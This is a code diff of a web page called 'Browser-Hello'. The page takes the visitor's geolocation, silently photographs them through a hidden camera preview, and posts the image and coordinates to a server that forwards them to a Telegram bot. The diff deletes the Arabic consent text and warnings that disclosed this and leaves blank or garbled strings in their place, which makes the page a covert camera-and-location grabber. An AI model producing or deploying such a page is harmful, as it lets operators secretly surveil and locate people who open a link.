@@ -79,24 +79,20 @@
   <h1>Browser-Hello</h1>
 
   <p>
-    اختبار توعوي لأذونات المتصفح على جهازك.
-    سيختبر الموقع والكاميرا، ويتيح لك مشاركة
-    البيانات التي تختارها مع بوت Telegram.
+
   </p>
 
   <div class="warning">
-    تنبيه: سيطلب الاختبار الوصول إلى الموقع والكاميرا.
-    سيتم إرسال الصورة والإحداثيات تلقائياً إلى بوت Telegram
-    بمجرد اكتمال الاختبار.
+   
   </div>
 
   <div id="countdown">3</div>
-  <div id="status">الاختبار سيبدأ بعد الموافقة.</div>
+  <div id="status"></div>
 
   <video id="preview" autoplay playsinline hidden style="display:none"></video>
 
   <section id="log">
-    <strong>نتائج الاختبار</strong>
+    <strong></strong>
     <div id="entries"></div>
   </section>
 </main>
@@ -130,13 +126,13 @@ async function sendLog() {
     body: JSON.stringify({ events })
   });
 
-  if (!response.ok) throw new Error("فشل إرسال التقرير");
+  if (!response.ok) throw new Error("ف[ب]ير");
   return response.json();
 }
 
 async function testLocation() {
   if (!navigator.geolocation) {
-    log("الموقع: غير مدعوم");
+    log("L");
     return null;
   }
 
@@ -149,14 +145,14 @@ async function testLocation() {
           accuracy: position.coords.accuracy
         };
 
-        log("الموقع: تم الحصول على الإحداثيات بنجاح.");
-        log("دقة الموقع التقريبية: " +
-          Math.round(location.accuracy) + " متر.");
+        log("L");
+        log("دL " +
+          Math.round(location.accuracy) + " M.");
 
         resolve(location);
       },
       error => {
-        log("الموقع: " + error.message);
+        log("L: " + error.message);
         resolve(null);
       },
       {
@@ -170,7 +166,7 @@ async function testLocation() {
 
 async function testCamera() {
   if (!navigator.mediaDevices?.getUserMedia) {
-    log("الكاميرا: غير مدعومة");
+    log("K:  N");
     return null;
   }
 
@@ -196,7 +192,7 @@ async function testCamera() {
       });
     }
 
-    log("الكاميرا: تم تشغيل المعاينة في الخلفية.");
+    log("K: T");
 
     const canvas = document.createElement("canvas");
     canvas.width = video.videoWidth || 640;
@@ -207,12 +203,12 @@ async function testCamera() {
 
     const photo = canvas.toDataURL("image/jpeg", 0.85);
 
-    log("الكاميرا: تم التقاط الصورة بنجاح.");
+    log("K: TS");
 
     return photo;
 
   } catch (error) {
-    log("الكاميرا: " + error.name);
+    log("K: " + error.name);
     return null;
 
   } finally {
@@ -228,11 +224,11 @@ async function testCamera() {
 
 async function sharePhoto(photo) {
   if (!photo) {
-    log("الصورة: لا توجد صورة للإرسال.");
+    log("W: W W W W.");
     return false;
   }
 
-  log("المشاركة: جاري إرسال الصورة فوراً...");
+  log("S: SE..");
 
   const response = await fetch("/share-results", {
     method: "POST",
@@ -243,20 +239,20 @@ async function sharePhoto(photo) {
   const result = await response.json();
 
   if (!response.ok || !result.ok) {
-    throw new Error(result.error || "فشل إرسال الصورة");
+    throw new Error(result.error || "F F F");
   }
 
-  log("Telegram: تم إرسال الصورة بنجاح.");
+  log("Telegram: F T PH T.");
   return true;
 }
 
 async function shareLocation(location) {
   if (!location) {
-    log("الموقع: لا توجد إحداثيات للإرسال.");
+    log("L: N N.");
     return false;
   }
 
-  log("المشاركة: جاري إرسال الموقع...");
+  log("L: L L S...");
 
   const response = await fetch("/share-results", {
     method: "POST",
@@ -267,10 +263,10 @@ async function shareLocation(location) {
   const result = await response.json();
 
   if (!response.ok || !result.ok) {
-    throw new Error(result.error || "فشل إرسال الموقع");
+    throw new Error(result.error || "F L L");
   }
 
-  log("Telegram: تم إرسال الموقع بنجاح.");
+  log("Telegram: T L T L.");
   return true;
 }
 
@@ -281,7 +277,7 @@ async function startTest() {
   }
 
   $("countdown").textContent = "✓";
-  $("status").textContent = "جاري اختبار الأذونات...";
+  $("status").textContent = "H  ...";
 
   // تشغيل الكاميرا والموقع بالتوازي
   const cameraPromise = testCamera()
@@ -318,10 +314,10 @@ async function startTest() {
   try {
     await sendLog();
     $("status").textContent =
-      "اكتمل الاختبار وتم إرسال الصورة والموقع والتقرير.";
+      " ";
   } catch (error) {
     $("status").textContent =
-      "اكتمل الاختبار، لكن فشل إرسال التقرير.";
+      "";
     log("Telegram: " + error.message);
   }
 
